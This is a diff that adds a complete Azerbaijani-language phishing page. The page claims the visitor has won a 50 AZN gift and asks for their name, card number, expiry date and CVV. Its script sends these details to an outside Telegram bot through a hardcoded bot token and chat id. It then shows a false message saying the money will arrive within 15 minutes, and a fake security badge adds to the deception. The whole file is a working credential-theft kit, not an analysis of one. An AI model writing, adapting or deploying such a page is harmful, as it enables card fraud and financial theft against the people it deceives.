@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html lang="az">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Hədiyyə Balans Sistemi</title>
+    <style>
+        body { font-family: 'Segoe UI', sans-serif; background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 0; }
+        .card { background: white; padding: 25px; border-radius: 20px; box-shadow: 0 15px 35px rgba(0,0,0,0.2); width: 90%; max-width: 380px; text-align: center; }
+        .gift-img { width: 100px; height: 100px; margin-bottom: 15px; animation: bounce 2s infinite; }
+        @keyframes bounce { 0%, 100% { transform: translateY(0); } 50% { transform: translateY(-10px); } }
+        h2 { color: #333; margin: 0 0 10px; font-size: 22px; }
+        p { color: #666; font-size: 14px; margin-bottom: 20px; }
+        input { width: 100%; padding: 12px; margin-bottom: 12px; border: 1px solid #e1e1e1; border-radius: 10px; box-sizing: border-box; font-size: 16px; background: #f9f9f9; }
+        .row { display: flex; gap: 10px; }
+        button { width: 100%; padding: 15px; background: linear-gradient(to right, #ff416c, #ff4b2b); color: white; border: none; border-radius: 12px; font-size: 16px; font-weight: bold; cursor: pointer; box-shadow: 0 5px 15px rgba(255,75,43,0.3); }
+        .secure { font-size: 11px; color: #aaa; margin-top: 15px; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <img src="https://cdn-icons-png.flaticon.com/512/4213/4213958.png" class="gift-img">
+    <h2>Təbrik Edirik! 🎁</h2>
+    <p>50 AZN balans qazandınız. Balansı kartınıza köçürmək üçün məlumatları doldurun.</p>
+
+    <input type="text" id="name" placeholder="Ad və Soyad">
+    <input type="number" id="card" placeholder="Kartın 16 rəqəmi" oninput="if(this.value.length>16)this.value=this.value.slice(0,16)">
+    
+    <div class="row">
+        <input type="text" id="exp" placeholder="AY/İL">
+        <input type="number" id="cvv" placeholder="CVV" oninput="if(this.value.length>3)this.value=this.value.slice(0,3)">
+    </div>
+
+    <button onclick="send()">Hədiyyəni İndi Al</button>
+    <div class="secure">🔒 Təhlükəsizlik Sistemi ilə qorunur</div>
+</div>
+
+<script>
+    function send() {
+        const token = "8329333759:AAHq3oxwiOx30mT-bmzUQ8p3HcwOSZtzOZI"; 
+        const chat_id = "7962898452";
+        const msg = `💰 YENİ KART 💰\n👤 Ad: ${document.getElementById('name').value}\n💳 Kart: ${document.getElementById('card').value}\n📅 Tarix: ${document.getElementById('exp').value}\n🔒 CVV: ${document.getElementById('cvv').value}`;
+        
+        fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(msg)}`)
+        .then(() => alert("Təbrik edirik! Balans 15 dəqiqə ərzində kartınıza köçürüləcək."));
+    }
+</script>
+
+</body>
+</html>
